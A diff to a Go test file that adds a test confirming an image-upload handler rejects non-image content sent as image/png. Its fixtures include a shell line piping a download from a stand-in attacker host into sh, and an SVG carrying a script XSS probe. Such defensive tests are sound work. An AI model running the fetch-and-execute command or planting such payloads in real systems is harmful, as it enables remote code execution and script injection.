@@ -87,6 +87,21 @@ func TestUploadImage_RejectsNonImageContentType(t *testing.T) {
 	assert.Equal(t, http.StatusUnsupportedMediaType, rec.Code)
 }
 
+func TestUploadImage_RejectsNonImageBytesClaimingToBeAnImage(t *testing.T) {
+	h := NewUploadImageHandler()
+	for name, body := range map[string][]byte{
+		"script": []byte("#!/bin/sh\ncurl evil.example | sh\n"),
+		"svg":    []byte(`<svg xmlns="http://www.w3.org/2000/svg"><script>alert(1)</script></svg>`),
+	} {
+		req := newUploadRequest(t, "333", "avatar.png", "image/png", body)
+		rec := httptest.NewRecorder()
+
+		h.UploadImage(rec, req)
+
+		assert.Equal(t, http.StatusUnsupportedMediaType, rec.Code, name)
+	}
+}
+
 func TestUploadImage_RejectsOversizedBody(t *testing.T) {
 	h := NewUploadImageHandler()
 	oversized := bytes.Repeat([]byte{0xff}, maxUploadImageBytes+1)
